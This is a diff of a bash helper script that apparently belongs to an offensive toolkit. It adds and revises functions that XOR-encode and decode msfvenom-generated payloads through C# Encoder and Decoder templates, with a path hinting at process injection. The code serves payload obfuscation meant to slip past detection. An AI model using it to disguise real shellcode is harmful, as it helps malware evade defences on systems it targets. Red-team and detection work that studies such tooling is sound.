@@ -194,18 +194,35 @@ decode_powershell() {
 
 encode_msfvenom_xor_csharp() {
     if [[ ! -f "$payload_output" ]]; then
-        echo "Payload output not found"
+        echo "No payload output found"
         return 1
     fi
     echo "Using payload file $payload_output"
-    payload=$(cat $payload_output)
     cp $SCRIPTDIR/../cs/Encoder.cs .
-    ivSeed=$(head -c 16 /dev/urandom | xxd -p | sed 's/../0x&, /g' | sed 's/, $//')
-    payload=$(escape_sed "$payload")
-    sed -E -i "s/\{payload\}/$payload/g" Encoder.cs
-    sed -E -i "s/\{ivSeed\}/$ivSeed/g" Encoder.cs
-    if [[ -z $encoded_payload_output ]]; then
-        encoded_payload_output="encoded_$payload_output"
+    ivSeed=$(head -c 16 /dev/urandom | xxd -p)
+    echo "Using IV seed: $ivSeed"
+    local payload_output_basename=$(basename "$payload_output")
+    local payload_output_dir=$(dirname "$payload_output")
+    encoded_payload_output="$payload_output_dir/encoded_$payload_output_basename"
+    dotnet run Encoder.cs "$payload_output" "$ivSeed" "$encoded_payload_output" "$encoding_type"
+}
+
+decode_msfvenom_xor_csharp() {
+    if [[ ! -f "$encoded_payload_output" ]]; then
+        echo "No encoded payload output found"
+        return 1
     fi
-    dotnet run Encoder.cs "$encoded_payload_output"
+    echo "Using encoded payload file $encoded_payload_output"
+    cp $SCRIPTDIR/../cs/Injection/CustomDecoder.cs .
+    cp $SCRIPTDIR/../cs/Decoder.cs .    
+    local payload=$(cat "$encoded_payload_output")
+    payload=$(escape_sed "$payload")
+    echo "s/\\{payload\\}/$payload/g" > temp.sed
+    sed -i -E -f temp.sed Decoder.cs
+    sed -i -E 's/^EncryptedPayload.*//g' Decoder.cs
+    sed -i -E 's/^payload\..*//g' Decoder.cs
+    local decoded_output_basename=$(basename "$encoded_payload_output" | sed 's/^encoded_//')
+    local decoded_output_dir=$(dirname "$encoded_payload_output")
+    local decoded_output="$decoded_output_dir/decoded_$decoded_output_basename"
+    dotnet run Decoder.cs > "$decoded_output"
 }
